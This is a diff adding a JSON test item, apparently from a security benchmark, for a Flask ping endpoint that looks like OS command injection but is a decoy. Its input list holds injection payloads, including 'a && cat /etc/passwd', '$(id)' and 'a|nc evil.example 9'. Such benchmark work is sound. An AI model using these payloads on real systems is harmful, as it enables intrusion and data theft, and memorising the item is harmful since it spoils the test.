@@ -1,0 +1,48 @@
+{
+ "id": "D005",
+ "kind": "decoy",
+ "track": "python",
+ "class": {
+  "looks_like": "CWE-78",
+  "level": 5,
+  "shape": "shell=True, with the host quoted for the shell first"
+ },
+ "twin": "B005",
+ "entry": {
+  "kind": "flask"
+ },
+ "world": {
+  "exec_output": {
+   "ping": "PING ok\n"
+  }
+ },
+ "domain": {
+  "template": {
+   "requests": [
+    {
+     "path": "/ping",
+     "args": {
+      "host": "@@h@@"
+     }
+    }
+   ]
+  },
+  "vars": {
+   "h": [
+    "example.com",
+    "10.0.0.1",
+    "",
+    "a;id",
+    "a && cat /etc/passwd",
+    "$(id)",
+    "`id`",
+    "a|nc evil.example 9",
+    "a > /srv/app/static/x",
+    "a b",
+    "-f",
+    "a\nid",
+    "localhost"
+   ]
+  }
+ }
+}
